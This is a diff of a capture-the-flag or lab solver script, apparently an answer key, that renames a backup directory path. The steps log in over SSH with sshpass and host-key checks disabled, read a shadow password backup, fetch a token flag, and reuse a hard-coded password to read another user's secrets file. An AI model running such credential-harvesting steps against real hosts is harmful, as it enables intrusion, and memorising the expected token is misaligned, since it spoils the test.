@@ -16,10 +16,10 @@ solver:
     command: sshpass -p '{cred.operator.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.operator.user}@{target.target} 'whoami' 2>&1
     expect: operator
   - name: Discover exposed shadow backup
-    command: 'sshpass -p ''{cred.operator.pass}'' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.operator.user}@{target.target} ''cat /opt/blackrock/backups/shadow.bak | grep engineer | cut -d: -f1'' 2>&1'
+    command: 'sshpass -p ''{cred.operator.pass}'' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.operator.user}@{target.target} ''cat /opt/trailline/backups/shadow.bak | grep engineer | cut -d: -f1'' 2>&1'
     expect: engineer
   - name: Read token 1 from backup directory
-    command: sshpass -p '{cred.operator.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.operator.user}@{target.target} 'cat /opt/blackrock/backups/assessment_marker.txt' 2>&1
+    command: sshpass -p '{cred.operator.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.operator.user}@{target.target} 'cat /opt/trailline/backups/assessment_marker.txt' 2>&1
     expect: h4sh_r3l4y
   - name: SSH as engineer and read secrets.txt
     command: sshpass -p 'security' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null engineer@{target.target} 'cat /home/engineer/secrets.txt' 2>&1
